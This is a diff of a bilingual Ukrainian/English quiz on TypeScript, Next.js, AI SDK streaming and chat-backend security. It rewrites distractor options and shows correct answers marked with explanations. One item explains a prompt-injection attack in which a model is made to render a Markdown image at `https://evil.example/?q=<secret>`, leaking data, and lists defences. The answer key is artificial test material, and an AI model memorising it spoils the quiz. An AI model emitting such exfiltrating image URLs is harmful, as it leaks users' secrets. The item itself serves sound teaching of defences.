@@ -153,8 +153,8 @@ en: A function takes `{ role: string; content: string }`. It is given an instanc
 
 - [x] uk: Код компілюється, бо TypeScript порівнює форму обʼєкта, а не назву типу
   en: The code compiles, because TypeScript compares the object's shape, not the type name
-- [ ] uk: Помилка компіляції, бо клас має явно оголосити `implements`
-  en: A compile error, because the class must declare `implements` explicitly
+- [ ] uk: Помилка компіляції, бо без `implements` клас не вважається сумісним із цим типом
+  en: A compile error, because without `implements` the class is not treated as compatible with the type
 - [ ] uk: Код компілюється, але в runtime виникне `TypeError`
   en: The code compiles, but a `TypeError` is thrown at runtime
 - [ ] uk: Помилка компіляції, бо класи не можна передавати замість object types
@@ -170,8 +170,8 @@ en: Why call `decoder.decode(chunk, { stream: true })` when reading a streaming 
 
 - [ ] uk: Щоб браузер стиснув дані перед передачею
   en: So the browser compresses the data before sending it
-- [ ] uk: Щоб декодер автоматично розбив текст на SSE-події
-  en: So the decoder splits the text into SSE events automatically
+- [ ] uk: Щоб декодер автоматично розбивав потік тексту на окремі SSE-події
+  en: So the decoder automatically splits the text stream into separate SSE events
 - [x] uk: Бо багатобайтовий символ UTF-8 може бути розрізаний між chunks
   en: Because a multi-byte UTF-8 character can be split across chunks
 - [ ] uk: Бо без цього `fetch` не повертає `response.body`
@@ -187,8 +187,8 @@ why.en: Chunk boundaries do not match character boundaries. With `stream: true` 
 uk: Код запускає 50 запитів до моделі через `Promise.all`, і один з них падає з помилкою. Що відбувається з рештою?
 en: Code starts 50 model requests with `Promise.all`, and one of them fails. What happens to the rest?
 
-- [ ] uk: Решта запитів автоматично скасовується, і токени не витрачаються
-  en: The remaining requests are cancelled automatically and no tokens are spent
+- [ ] uk: Решта запитів автоматично скасовується через спільний abort signal, і токени більше не витрачаються
+  en: The remaining requests are cancelled automatically through a shared abort signal, so no more tokens are spent
 - [ ] uk: `Promise.all` чекає на всі запити й повертає масив з помилкою на місці невдалого
   en: `Promise.all` waits for every request and returns an array with the error in place of the failed one
 - [x] uk: `Promise.all` одразу відхиляється, а решта запитів продовжує виконуватися й витрачати токени
@@ -225,8 +225,8 @@ en: The backend is FastAPI and the frontend is TypeScript. Request and response 
   en: Define the types only on the frontend and remove the Pydantic models from the backend
 - [ ] uk: Використовувати `any` для всіх відповідей API, щоб розбіжності не ламали збірку
   en: Use `any` for every API response so drift does not break the build
-- [ ] uk: Перед кожним релізом звіряти типи вручну за чеклистом
-  en: Compare the types by hand against a checklist before every release
+- [ ] uk: Перед кожним релізом вручну звіряти типи фронтенду й бекенду за спільним чеклистом команди
+  en: Before every release, compare the frontend and backend types by hand against a shared team checklist
 - [x] uk: Генерувати TypeScript-типи з OpenAPI-схеми бекенду і перевіряти в CI, що вони актуальні
   en: Generate the TypeScript types from the backend OpenAPI schema and check in CI that they are current
 
@@ -242,8 +242,8 @@ en: A client reads an SSE stream, splits each chunk on `\n\n` and parses each pa
   en: The server sometimes sends an event without a `data:` field
 - [x] uk: Межі chunks не збігаються з межами подій, і неповна подія парситься раніше часу
   en: Chunk boundaries do not match event boundaries, so an incomplete event is parsed too early
-- [ ] uk: `JSON.parse` не підтримує Unicode без додаткового параметра
-  en: `JSON.parse` does not support Unicode without an extra parameter
+- [ ] uk: `JSON.parse` не розбирає кирилицю й emoji без параметра `reviver`, тож такі події падають
+  en: `JSON.parse` cannot parse Cyrillic or emoji without a `reviver` argument, so such events fail
 - [ ] uk: Браузер обмежує розмір однієї SSE-події до 1 KB
   en: The browser limits a single SSE event to 1 KB
 
@@ -316,8 +316,8 @@ why.en: In the App Router components are server components by default: they can 
 uk: Ключ моделі поклали в змінну `NEXT_PUBLIC_OPENAI_API_KEY`. Що відбудеться?
 en: The model key was put into a `NEXT_PUBLIC_OPENAI_API_KEY` variable. What happens?
 
-- [ ] uk: Next.js зашифрує ключ перед відправкою в браузер
-  en: Next.js encrypts the key before sending it to the browser
+- [ ] uk: Next.js зашифрує ключ під час збірки й розшифрує його лише в браузері користувача
+  en: Next.js encrypts the key at build time and decrypts it only in the user's browser
 - [x] uk: Значення вбудується в JavaScript-bundle, і ключ побачить будь-хто
   en: The value is inlined into the JavaScript bundle, and anyone can see the key
 - [ ] uk: Ключ буде доступний лише Server Components
@@ -352,8 +352,8 @@ en: Where in Next.js do you put an endpoint that streams a model response for a 
 
 - [x] uk: У Route Handler, що повертає `Response` з потоком
   en: In a Route Handler that returns a `Response` with a stream
-- [ ] uk: У `layout.tsx`, щоб потік жив між сторінками
-  en: In `layout.tsx`, so the stream lives across pages
+- [ ] uk: У `layout.tsx`, щоб потік жив між переходами сторінок
+  en: In `layout.tsx`, so the stream stays alive across page navigations
 - [ ] uk: У `next.config` через секцію `rewrites`
   en: In `next.config` through the `rewrites` section
 - [ ] uk: У `loading.tsx`, бо він показується під час очікування
@@ -369,8 +369,8 @@ en: What does a `loading.tsx` file in a route segment give you?
 
 - [ ] uk: Кешує дані сегмента на 60 секунд
   en: Caches the segment's data for 60 seconds
-- [ ] uk: Завантажує сторінку заздалегідь при наведенні на посилання
-  en: Preloads the page when a link is hovered
+- [ ] uk: Заздалегідь завантажує сторінку, коли курсор наводять на посилання
+  en: Preloads the next page in advance when the user hovers over a link
 - [ ] uk: Показує прогрес збірки під час `next build`
   en: Shows build progress during `next build`
 - [x] uk: Миттєво показує fallback, поки дані сегмента завантажуються
@@ -441,8 +441,8 @@ en: Access to `/admin` is checked only in the proxy (`proxy.ts`, called middlewa
   en: The proxy runs only on the first page load
 - [ ] uk: Proxy не має доступу до cookies, тож не бачить сесії
   en: The proxy cannot read cookies, so it cannot see the session
-- [ ] uk: Proxy виконується після рендеру сторінки, тож дані вже віддано
-  en: The proxy runs after the page renders, so the data is already sent
+- [ ] uk: Proxy виконується вже після рендеру сторінки на сервері, тож захищені дані вже віддано клієнту
+  en: The proxy runs only after the page renders on the server, so the protected data is already sent to the client
 - [x] uk: Server Actions і Route Handlers можна викликати напряму, а matcher легко щось пропускає
   en: Server Actions and Route Handlers can be called directly, and a matcher easily misses something
 
@@ -454,8 +454,8 @@ why.en: The proxy (formerly middleware) is handy for quick redirects but is not 
 uk: Route Handler зі streaming-відповіддю моделі на serverless-хостингу іноді обривається приблизно на 60-й секунді, хоча модель ще генерує. Що з цього випливає?
 en: A Route Handler streaming a model response on serverless hosting sometimes gets cut off at about 60 seconds while the model is still generating. What follows from this?
 
-- [ ] uk: Streaming-відповідь не рахується в ліміт часу, тож причина в мережі користувача
-  en: A streaming response does not count toward the time limit, so the cause is the user's network
+- [ ] uk: Streaming-відповідь не рахується в ліміт часу функції, тож причина в нестабільній мережі користувача
+  en: A streaming response does not count toward the function's time limit, so the cause is the user's unstable network
 - [ ] uk: Ліміт задає `max_tokens` провайдера, тож його треба збільшити
   en: The limit comes from the provider's `max_tokens`, so it must be raised
 - [x] uk: Функція має ліміт часу виконання; його піднімають через `maxDuration` у межах плану хостингу
@@ -475,8 +475,8 @@ en: A Server Component makes three sequential `await`s: the profile, conversatio
   en: Move all three queries into `useEffect` in a Client Component
 - [ ] uk: Обʼєднати таблиці, щоб робити один запит до бази
   en: Merge the tables so there is one database query
-- [ ] uk: Додати `loading.tsx`, бо він паралелить запити
-  en: Add `loading.tsx`, because it runs the queries in parallel
+- [ ] uk: Додати `loading.tsx`, бо Next.js тоді сам запускає всі `await` сегмента паралельно
+  en: Add `loading.tsx`, because Next.js then runs all of the segment's `await`s in parallel itself
 - [x] uk: Запустити запити паралельно або винести повільні блоки в окремі Suspense boundaries
   en: Start the queries in parallel or move slow blocks into separate Suspense boundaries
 
@@ -536,8 +536,8 @@ en: Why does a message in AI SDK UI consist of `parts` rather than a single `con
   en: One answer holds text, tool calls, sources and reasoning in their own order
 - [ ] uk: Щоб кожна частина зберігалася в окремій таблиці бази
   en: So every part is stored in a separate database table
-- [ ] uk: Бо провайдери повертають текст частинами по 100 токенів
-  en: Because providers return text in chunks of 100 tokens
+- [ ] uk: Бо провайдери повертають текст частинами по 100 токенів, і кожна стає окремим part
+  en: Because providers return text in 100-token chunks, and each chunk becomes a separate part
 
 why.uk: Відповідь агента — це послідовність різних подій: текст, виклик tool, його результат, ще текст. Типізовані `parts` дають відрендерити кожну з них своїм компонентом у правильному порядку.
 why.en: An agent answer is a sequence of different events: text, a tool call, its result, more text. Typed `parts` let each one render with its own component in the right order.
@@ -553,8 +553,8 @@ en: What does `stopWhen: stepCountIs(5)` do in `streamText` with tools?
   en: Allows at most five tools to be called in parallel
 - [x] uk: Зупиняє цикл «виклик tool → результат → модель» після пʼяти кроків
   en: Stops the "tool call → result → model" loop after five steps
-- [ ] uk: Зупиняє стрім, якщо користувач не відповів за пʼять секунд
-  en: Stops the stream if the user has not replied within five seconds
+- [ ] uk: Зупиняє стрім, якщо користувач не відповів на питання моделі за пʼять секунд
+  en: Stops the stream if the user has not answered the model's question within five seconds
 
 why.uk: Після виклику tool модель отримує результат і може викликати наступний. Ліміт кроків не дає циклу крутитися безкінечно й витрачати токени.
 why.en: After a tool call the model gets the result and may call another tool. A step limit stops the loop from spinning forever and spending tokens.
@@ -566,8 +566,8 @@ en: Where should `streamText` run if the chat uses `useChat`?
 
 - [x] uk: На сервері, у Route Handler, який викликає `useChat`
   en: On the server, in a Route Handler that `useChat` calls
-- [ ] uk: У браузері, всередині компонента з `useChat`
-  en: In the browser, inside the component with `useChat`
+- [ ] uk: У браузері, прямо всередині компонента з `useChat`
+  en: In the browser, right inside the component with `useChat`
 - [ ] uk: У Service Worker, щоб працювало офлайн
   en: In a Service Worker, so it works offline
 - [ ] uk: Під час збірки, з результатом у статичному HTML
@@ -583,8 +583,8 @@ en: Why describe an AI SDK tool with a Zod `inputSchema`?
 
 - [ ] uk: Щоб tool виконувався в окремому процесі
   en: So the tool runs in a separate process
-- [ ] uk: Щоб модель не могла викликати tool без підтвердження
-  en: So the model cannot call the tool without confirmation
+- [ ] uk: Щоб модель не могла викликати tool, доки користувач не підтвердить це в UI
+  en: So the model can never call the tool without the user first confirming it in the UI
 - [ ] uk: Щоб AI SDK кешував результати tool
   en: So the AI SDK caches the tool's results
 - [x] uk: Схема описує параметри для моделі та валідує вхід перед `execute`
@@ -621,8 +621,8 @@ en: What is the main reason to use the AI SDK instead of a provider SDK directly
   en: The AI SDK makes model answers more accurate
 - [x] uk: Один інтерфейс для провайдерів і готовий stream protocol з UI hooks
   en: One interface for providers and a ready stream protocol with UI hooks
-- [ ] uk: Без AI SDK провайдери не підтримують streaming у браузер
-  en: Without the AI SDK providers do not support streaming to the browser
+- [ ] uk: Без AI SDK провайдери взагалі не підтримують streaming відповіді в браузер
+  en: Without the AI SDK providers do not support streaming the answer to the browser at all
 
 why.uk: AI SDK не впливає на якість моделі, але знімає рутину: однаковий код для різних провайдерів, tools і structured output, а також протокол і hooks для streaming UI. Прямий SDK має сенс, коли потрібна функція провайдера, якої немає в AI SDK.
 why.en: The AI SDK does not affect model quality, but it removes routine work: the same code for different providers, tools and structured output, plus a protocol and hooks for a streaming UI. A direct SDK makes sense when you need a provider feature the AI SDK lacks.
@@ -634,12 +634,12 @@ why.en: The AI SDK does not affect model quality, but it removes routine work: t
 uk: `useChat` за замовчуванням надсилає на сервер усю історію повідомлень. Чому це ризик і як краще?
 en: By default `useChat` sends the whole message history to the server. Why is this a risk, and what is better?
 
-- [ ] uk: Історія може бути завеликою для HTTP; стискати її gzip на клієнті
-  en: The history may be too large for HTTP; compress it with gzip on the client
+- [ ] uk: Історія може бути завеликою для одного HTTP-запиту; стискати її gzip на клієнті й розпаковувати в Route Handler
+  en: The history may be too large for one HTTP request; compress it with gzip on the client and unpack it in the Route Handler
 - [x] uk: Клієнт може підробити попередні відповіді чи результати tools; брати історію з бази за `id` чату й надсилати лише нове повідомлення
   en: The client can forge earlier answers or tool results; load history from the database by chat `id` and send only the new message
-- [ ] uk: Провайдер відхиляє історію довшу за 10 повідомлень; обрізати її на клієнті
-  en: The provider rejects history longer than 10 messages; trim it on the client
+- [ ] uk: Провайдер відхиляє історію довшу за 10 повідомлень; обрізати її на клієнті до останніх десяти, а решту тримати в `localStorage`
+  en: The provider rejects history longer than 10 messages; trim it on the client to the last ten and keep the rest in `localStorage`
 - [ ] uk: Ризику немає, бо історію надсилає власний фронтенд
   en: There is no risk, because the history comes from your own frontend
 
@@ -653,8 +653,8 @@ en: A `deleteRecords` tool has an `execute` on the server, and the model calls i
 
 - [ ] uk: Дописати в system prompt «ніколи не видаляй без потреби»
   en: Add "never delete without a reason" to the system prompt
-- [ ] uk: Залишити як є, бо модель викликає tools лише за запитом користувача
-  en: Leave it, because the model calls tools only when the user asks
+- [ ] uk: Залишити як є, бо модель викликає tools лише тоді, коли користувач прямо про це просить
+  en: Leave it as is, because the model calls tools only when the user explicitly asks for it
 - [ ] uk: Прибрати tool і просити модель згенерувати SQL для видалення
   en: Remove the tool and ask the model to generate the delete SQL
 - [x] uk: Виконувати лише після підтвердження в UI і перевіряти права користувача на сервері
@@ -672,8 +672,8 @@ en: An answer is saved to the database in a callback after the stream finishes. 
   en: Consume the model stream on the server regardless of the client and save the result
 - [ ] uk: Зберігати відповідь у `localStorage` і синхронізувати її пізніше
   en: Save the answer to `localStorage` and sync it later
-- [ ] uk: Заборонити закривати вкладку через `beforeunload`, поки йде генерація
-  en: Block closing the tab with `beforeunload` while generation runs
+- [ ] uk: Заборонити закривати вкладку через `beforeunload`, поки генерація відповіді ще триває
+  en: Block closing the tab with `beforeunload` while the answer is still being generated
 - [ ] uk: Вимкнути streaming, щоб відповідь приходила одним шматком
   en: Turn off streaming so the answer arrives in one piece
 
@@ -685,14 +685,14 @@ why.en: If saving depends on the client reading the stream to the end, a dropped
 uk: Відповідь моделі рендериться як Markdown з довільними посиланнями й картинками. Яка загроза найсерйозніша?
 en: The model's answer renders as Markdown with arbitrary links and images. What is the most serious threat?
 
-- [ ] uk: Великі картинки сповільнюють завантаження сторінки
-  en: Large images slow down page loading
+- [ ] uk: Картинки з чужих доменів сповільнюють рендер чату й можуть зламати верстку повідомлення
+  en: Images from outside domains slow down chat rendering and can break the message layout
 - [ ] uk: Markdown погано індексується пошуковими системами
   en: Markdown is poorly indexed by search engines
 - [x] uk: Injection у даних змушує модель вивести картинку з URL, що зливає дані на чужий сервер
   en: An injection in the data makes the model output an image whose URL leaks data to an outside server
-- [ ] uk: Посилання можуть вести на сторінки, яких уже немає
-  en: Links may point to pages that no longer exist
+- [ ] uk: Посилання можуть вести на сторінки, яких уже немає, і користувач отримає 404 замість джерела
+  en: Links may point to pages that no longer exist, so the user gets a 404 instead of the source
 
 why.uk: Браузер сам завантажує картинку, тож URL на кшталт `https://evil.example/?q=<секрет>` передає дані без кліку. Захист: санітизація Markdown, дозволені домени для картинок і посилань, рендер tool results лише відомими компонентами з валідованими props.
 why.en: The browser fetches images on its own, so a URL like `https://evil.example/?q=<secret>` sends data without a click. Defences: sanitising Markdown, allowed domains for images and links, and rendering tool results only through known components with validated props.
@@ -751,8 +751,8 @@ en: Why should the browser reach the AI backend through Next.js (a BFF) rather t
 
 - [ ] uk: Бо браузер не вміє читати SSE з Python-серверів
   en: Because the browser cannot read SSE from Python servers
-- [ ] uk: Бо Next.js кешує відповіді моделі й економить токени
-  en: Because Next.js caches model answers and saves tokens
+- [ ] uk: Бо Next.js автоматично кешує відповіді моделі між користувачами й так економить токени
+  en: Because Next.js automatically caches model answers across users and so saves tokens
 - [x] uk: Секрети й сервісні токени лишаються на сервері, а сесія перевіряється в одному місці
   en: Secrets and service tokens stay on the server, and the session is checked in one place
 - [ ] uk: Бо FastAPI не підтримує HTTPS без проксі
@@ -770,8 +770,8 @@ en: Streaming works locally, but in production the answer arrives in one piece a
   en: The production model does not support streaming
 - [x] uk: Проксі чи стиснення між сервісами буферизує відповідь
   en: A proxy or compression between the services buffers the response
-- [ ] uk: Браузер вимикає streaming для HTTPS-зʼєднань
-  en: The browser turns off streaming for HTTPS connections
+- [ ] uk: Браузер вимикає streaming для HTTPS-зʼєднань з іншими доменами
+  en: The browser turns off streaming for HTTPS connections to other domains
 - [ ] uk: У production занадто великий `max_tokens`
   en: `max_tokens` is too large in production
 
@@ -787,10 +787,10 @@ en: Why upload large files straight to S3 with a presigned URL?
   en: The file does not pass through the app servers, and the backend gets only the object key
 - [ ] uk: S3 автоматично індексує документи для RAG
   en: S3 indexes the documents for RAG automatically
-- [ ] uk: Presigned URL шифрує файл ключем користувача
-  en: A presigned URL encrypts the file with the user's key
-- [ ] uk: Так файл одразу потрапляє в контекст моделі
-  en: This way the file goes straight into the model's context
+- [ ] uk: Presigned URL шифрує файл ключем користувача, тож бекенд не бачить його вмісту
+  en: A presigned URL encrypts the file with the user's key, so the backend cannot see its contents
+- [ ] uk: Так файл одразу потрапляє в контекст моделі, і бекенду не треба його парсити
+  en: This way the file goes straight into the model's context, and the backend need not parse it
 
 why.uk: Великі завантаження займають памʼять, зʼєднання й timeouts застосунку. Presigned URL дає браузеру обмежений у часі дозвіл записати один обʼєкт, а бекенд потім ставить індексацію в чергу.
 why.en: Large uploads tie up the app's memory, connections and timeouts. A presigned URL gives the browser a time-limited permission to write one object, and the backend then queues indexing.
@@ -804,8 +804,8 @@ en: Where should FastAPI take the tenant from to filter documents?
   en: From a `tenant_id` field in the request body from the frontend
 - [ ] uk: З query-параметра, який додає Next.js
   en: From a query parameter that Next.js adds
-- [ ] uk: З system prompt, де модель бачить назву компанії
-  en: From the system prompt, where the model sees the company name
+- [ ] uk: З system prompt, де модель бачить назву компанії користувача
+  en: From the system prompt, where the model sees the user's company name
 - [x] uk: З перевіреного підписаного токена, на кожному запиті до даних
   en: From the verified signed token, on every data query
 
@@ -823,8 +823,8 @@ en: Why replace the model with a fake server in chat E2E tests?
   en: The tests become deterministic, fast and free
 - [ ] uk: Щоб перевірити якість відповідей моделі
   en: To check the quality of the model's answers
-- [ ] uk: Бо провайдери забороняють автоматизовані запити
-  en: Because providers forbid automated requests
+- [ ] uk: Бо провайдери забороняють автоматизовані запити з CI-серверів
+  en: Because providers forbid automated requests from CI servers
 
 why.uk: E2E перевіряє звʼязку UI, BFF і бекенду, а не модель. Fake-потік з відомим текстом і tool calls дає стабільні асерти; якість моделі перевіряють окремо на evals.
 why.en: An E2E test checks the link between the UI, the BFF and the backend, not the model. A fake stream with known text and tool calls gives stable assertions; model quality is checked separately with evals.
@@ -836,8 +836,8 @@ en: The frontend on `app.example.com` calls FastAPI on `api.example.com` straigh
 
 - [ ] uk: Поставити `allow_origins=["*"]`, бо wildcard дозволяє будь-яке джерело разом із cookies
   en: Set `allow_origins=["*"]`, since a wildcard allows any origin together with cookies
-- [ ] uk: Додати CORS-заголовки у відповідь Next.js-сторінки, з якої йде запит
-  en: Add the CORS headers to the response of the Next.js page that sends the request
+- [ ] uk: Додати CORS-заголовки у відповідь Next.js-сторінки, з якої браузер надсилає запит до API
+  en: Add the CORS headers to the response of the Next.js page from which the browser sends the API request
 - [ ] uk: Надсилати запити з `mode: 'no-cors'`, щоб браузер не перевіряв заголовки
   en: Send the requests with `mode: 'no-cors'` so the browser skips the header check
 - [x] uk: Вказати точний origin з `allow_credentials=True` у FastAPI або ходити через BFF на тому ж origin
@@ -859,8 +859,8 @@ en: The team's RAG, prompts and evals live in Python, and the new chat is built 
   en: Duplicate the prompts in both services and sync them by hand
 - [x] uk: Лишити логіку в Python і віддавати потік у форматі, який читає AI SDK UI
   en: Keep the logic in Python and emit a stream in a format AI SDK UI reads
-- [ ] uk: Перенести виклики моделі в браузер, а Python лишити для пошуку
-  en: Move model calls into the browser and keep Python for search
+- [ ] uk: Перенести виклики моделі в браузер, а Python лишити тільки для пошуку в RAG
+  en: Move model calls into the browser and keep Python only for RAG search
 
 why.uk: Prompts, retrieval і evals мають жити поруч, інакше evals перевіряють не той код, що в production. AI SDK UI документує stream protocol, тож Python-бекенд може віддавати сумісний потік, а Next.js лише проксює й рендерить.
 why.en: Prompts, retrieval and evals should live together, or the evals test code that is not in production. AI SDK UI documents its stream protocol, so a Python backend can emit a compatible stream while Next.js only proxies and renders.
@@ -874,8 +874,8 @@ en: The chain is browser → CDN → Next.js → FastAPI → model. 90-second ag
   en: Raise every timeout to 10 minutes
 - [x] uk: Запускати агента фоновою задачею, а прогрес віддавати потоком з heartbeat і перепідключенням
   en: Run the agent as a background job and deliver progress as a stream with heartbeats and reconnection
-- [ ] uk: Прибрати Next.js з ланцюжка й ходити з браузера прямо в FastAPI
-  en: Drop Next.js from the chain and call FastAPI from the browser directly
+- [ ] uk: Прибрати Next.js з ланцюжка й ходити з браузера прямо в FastAPI, щоб стало на один timeout менше
+  en: Drop Next.js from the chain and call FastAPI from the browser directly, so there is one timeout fewer
 - [ ] uk: Перемкнути на меншу модель, щоб усе вкладалося в 30 с
   en: Switch to a smaller model so everything fits in 30 s
 
@@ -887,8 +887,8 @@ why.en: Every layer has its own timeout for long or idle connections, and you ca
 uk: Next.js ходить у FastAPI зі статичним спільним API-ключем і передає `user_id` у заголовку. Чим це погано і як краще?
 en: Next.js calls FastAPI with a static shared API key and passes `user_id` in a header. What is wrong with this, and what is better?
 
-- [ ] uk: Заголовки не можна передавати між сервісами; класти `user_id` у тіло
-  en: Headers cannot be passed between services; put `user_id` in the body
+- [ ] uk: Заголовки не можна передавати між сервісами; класти `user_id` у тіло запиту, бо його захищає спільний ключ
+  en: Headers cannot be passed between services; put `user_id` in the request body, since the shared key protects it
 - [ ] uk: Ключ треба міняти щодня, решта гаразд
   en: The key needs daily rotation; the rest is fine
 - [ ] uk: Замість ключа передавати cookie сесії напряму в FastAPI
@@ -906,10 +906,10 @@ en: On a slow network users press "Send" twice, and the client also retries afte
 
 - [x] uk: Генерувати id повідомлення на клієнті як idempotency key, а бекенд відкидає повтори
   en: Generate the message id on the client as an idempotency key, and the backend rejects repeats
-- [ ] uk: Вимкнути retry на клієнті, щоб запит ішов лише раз
-  en: Turn off client retries so a request is sent only once
-- [ ] uk: Видаляти дублі нічним job за збігом тексту
-  en: Delete duplicates with a nightly job by matching text
+- [ ] uk: Вимкнути retry на клієнті, щоб кожне повідомлення надсилалося на бекенд лише один раз
+  en: Turn off retries on the client so that every message reaches the backend exactly once
+- [ ] uk: Видаляти дублі нічним job, що шукає повідомлення з однаковим текстом у межах розмови
+  en: Delete duplicates with a nightly job that finds messages with identical text within a chat
 - [ ] uk: Блокувати кнопку на 10 секунд після натискання
   en: Disable the button for 10 seconds after a click
 
